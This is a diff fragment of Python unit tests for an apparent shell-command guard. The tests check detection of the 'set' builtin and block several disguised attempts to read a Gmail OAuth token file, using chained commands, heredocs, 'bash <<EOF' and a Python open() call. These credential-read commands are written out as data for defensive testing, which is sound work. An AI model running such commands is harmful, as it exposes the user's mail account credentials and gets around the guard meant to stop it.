+                  "set>/dev/null -o posix", "set$x -f", "# it's\nset -f\n# don't", "echo hi # it's\nset -f; echo '", "echo $'it\\'s'; set -f; echo '", "cat <<- EOF set -f",
+                  "echo \"a\nb\"; set -f", "true &&\nset -f", "< /dev/null set -f", "0< f set -f", "2< f set -o posix", "{fd}< f set -f", "* set -f", "???? set -f"):
+            with self.subTest(c):
+                self.assertTrue(sg._set_builtin(c))
+
+    def test_the_word_walk_leaves_set_as_an_argument_alone(self):
+        for c in ("python3 x.py set a.md --text \"it's\"", "git config set a b", "gh variable set X", "echo set", "x=1 python3 x.py set a.md 2>&1 | tail -1", "python3 x.py set a.md < in.txt", "< in.txt python3 x.py set a.md",
+                  "cd /tmp; date; python3 x.py set a.md --text \"PR #476, (a) [b]\" 2>&1 | tail -1"):
+            with self.subTest(c):
+                self.assertFalse(sg._set_builtin(c))
+
+    def test_a_real_read_of_the_token_folder_is_refused_beside_a_set_argument(self):
+        for c in ("python3 x.py set a.md; cat ~/.config/afa/gmail/token.json", "python3 x.py set a.md\ncat ~/.config/afa/gmail/token.json",
+                  "python3 x.py set a.md\ncat >> s.md <<'EOF'\nsee ~/.config/afa/gmail/token.json\nEOF",
+                  "python3 x.py set a.md\nbash <<'EOF'\ncat ~/.config/afa/gmail/token.json\nEOF",
+                  "python3 x.py set a.md\npython3 - <<'EOF'\nopen('/home/u/.config/afa/gmail/token.json').read()\nEOF",
+                  "python3 x.py set a.md; S=/tmp/x && cat > $S/n <<'EOF'\nsend it with users/me/messages/send\nEOF"):
+            with self.subTest(c):
+                self.blocked(c, "G")
 
 
 if __name__ == "__main__":
